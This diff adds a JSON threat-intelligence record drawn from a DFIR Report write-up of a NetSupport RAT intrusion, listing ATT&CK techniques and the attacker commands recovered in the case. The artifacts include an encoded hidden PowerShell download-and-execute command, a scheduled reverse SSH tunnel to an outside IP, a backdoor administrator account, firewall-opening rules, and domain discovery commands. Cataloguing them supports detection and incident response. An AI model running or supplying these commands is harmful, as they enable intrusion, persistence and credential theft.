@@ -1,0 +1,319 @@
+{
+ "id": "2023-10-30-dfir-report-netsupport-intrusion-results-in-domain-compromise",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "NetSupport Intrusion Results in Domain Compromise",
+ "url": "https://thedfirreport.com/2023/10/30/netsupport-intrusion-results-in-domain-compromise/",
+ "published": "2023-10-30",
+ "summary": "NetSupport Manager is one of the oldest third-party remote access tools still currently on the market with over 33 years of history. This is the first time we will report on a NetSupport RAT intrusion, but malicious use of this tool dates back to at least 2016. During this report, we will analyze a case […]",
+ "techniques": [
+  "T1090",
+  "T1065",
+  "T1059.007",
+  "T1059.003",
+  "T1059.001",
+  "T1547.001",
+  "T1053.005",
+  "T1136.001",
+  "T1562.001",
+  "T1003.003",
+  "T1003.001",
+  "T1572",
+  "T1047",
+  "T1021.001",
+  "T1033",
+  "T1069.002",
+  "T1018",
+  "T1082",
+  "T1057",
+  "T1087.002",
+  "T1087.001",
+  "T1560.001",
+  "T1027",
+  "T1140",
+  "T1036.004",
+  "T1021.002",
+  "T1570",
+  "T1204.002",
+  "T1482",
+  "T1615"
+ ],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\Windows\\System32\\cmd.exe\" /c PowersheLl -nop -w hidden -ep bypaSS -enC SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAGMAbABpAGUAbgB0ACkALgBkAG8AdwBuAGwAbwBhAGQAcwB0AHIAaQBuAGcAKAAiAGgAdAB0AHAAOgAvAC8AMQBvAHQAYQBsAC4AYwBvAG0ALwBpAG4AZABlAHgALwBpAG4AZABlAHgALgBwAGgAcAAiACkA",
+   "program": "cmd.exe",
+   "section": "NetSupport Deployment"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+   "section": "NetSupport Deployment"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+   "section": "NetSupport Deployment"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks.exe /create /sc minute /mo 1 /tn \"SSH Server\" /rl highest /tr \"C:\\ProgramData\\sshd\\sshd.exe -f C:\\ProgramData\\sshd\\config\\sshd_config\"",
+   "program": "schtasks.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks.exe /create /sc minute /mo 1 /tn \"SSH Key Exchange\" /rl highest /tr \"C:\\ProgramData\\sshd\\ssh.exe -i C:\\ProgramData\\sshd\\config\\keys\\id_rsa -N -R 369:127.0.0.1:2222 root@185.206.146.129 -o StrictHostKeyChecking=no -o ServerAliveInterval=60 -o ServerAliveCountMax=15\"",
+   "program": "schtasks.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net user WDAGUtilityAccount2 Decryptme1488@ /add",
+   "program": "net.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup Administrators WDAGUtilityAccount2 /add",
+   "program": "net.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup \"Remote Desktop Users\" WDAGUtilityAccount2 /add",
+   "program": "net.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "c:\\users\\public\\mpms.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C netsh advfirewall firewall add rule dir=in name=\"DCOM\" program=C:\\Windows\\system32\\svchost.exe service=rpcss action=allow protocol=TCP localport=135 > C:\\Windows\\Temp\\VlPWyecW.tmp 2>&1",
+   "program": "cmd.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C netsh advfirewall firewall add rule dir=in name =\"WMI\" program=C:\\Windows\\system32\\svchost.exe service=winmgmt action = allow protocol=TCP localport=any > C:\\Windows\\Temp\\XsssmLZZ.tmp 2>&1",
+   "program": "cmd.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C netsh advfirewall firewall add rule dir=in name =\"UnsecApp\" program=C:\\Windows\\system32\\wbem\\unsecapp.exe action=allow > C:\\Windows\\Temp\\HaALurWi.tmp 2>&1",
+   "program": "cmd.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C netsh advfirewall firewall add rule dir=out name =\"WMI_OUT\" program=C:\\Windows\\system32\\svchost.exe service=winmgmt action=allow protocol=TCP localport=any > C:\\Windows\\Temp\\WkiMfXXo.tmp 2>&1",
+   "program": "cmd.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /Q /c start \"\" %%programdata%%\\schcache\\mswow86.exe",
+   "program": "cmd.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /Q /c schtasks.exe /create /sc onlogon /tn \"Wow64 Subsystem\" /rl highest /tr \"%%programdata%%\\schcache\\mswow86.exe",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "tasklist | find /i \"lsas\"",
+   "program": "tasklist.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net user /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net user <PRIV_ACCOUNT>",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \"Domain Admins\" /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net user <PRIV_ACC> /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net view \\\\<DOMAIN_NAME>.local\\sysvol",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "find /i \"ssh\"",
+   "program": "find",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net view REDACTED",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C net group /domain > C:\\Windows\\Temp\\aWatKmSa.tmp 2>&1",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /Q /c cmdkey /list 1> \\\\127.0.0.1\\ADMIN$\\__REDACTED 2>&1",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /Q /c dor 1> \\\\127.0.0.1\\ADMIN$\\____REDACTED 2>&1",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /Q /c whoami 1> \\\\127.0.0.1\\ADMIN$\\____REDACTED 2>&1",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /Q /c cd \\ 1> \\\\127.0.0.1\\ADMIN$\\____REDACTED 2>&1",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /Q /c cd 1> \\\\127.0.0.1\\ADMIN$\\____REDACTED 2>&1",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /Q /c cd programdata 1> \\\\127.0.0.1\\ADMIN$\\____REDACTED 2>&1",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /Q /c ls 1> \\\\127.0.0.1\\ADMIN$\\____REDACTED 2>&1",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /Q /c dir 1> \\\\127.0.0.1\\ADMIN$\\____REDACTED 2>&1",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /Q /c expand cache.cab -F:* c:\\programdata 1> \\\\127.0.0.1\\ADMIN$\\____REDACTED 2>&1",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /Q /c whoami /all 1> \\\\127.0.0.1\\ADMIN$\\____REDACTED 2>&1",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\start.bat",
+   "section": "Discovery"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\ntds.bat",
+   "section": "Discovery"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Users\\Public\\netscan_portable\\64-bit\\netscan.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -w hidden -C \"Get-WinEvent -Logname 'security' -FilterXPath '*[System[EventID=4624]]' -MaxEvents 1 | sort-object timeCreated | select-object -ExpandProperty message\"",
+   "program": "powershell.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -w hidden -C \"Get-WinEvent -Logname 'security' -FilterXPath '*[System[EventID=4624]]' | sort-object timeCreated | select-object -ExpandProperty message\"",
+   "program": "powershell.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\schcache\\mswow86.exe",
+   "section": "NetSupport"
+  }
+ ]
+}
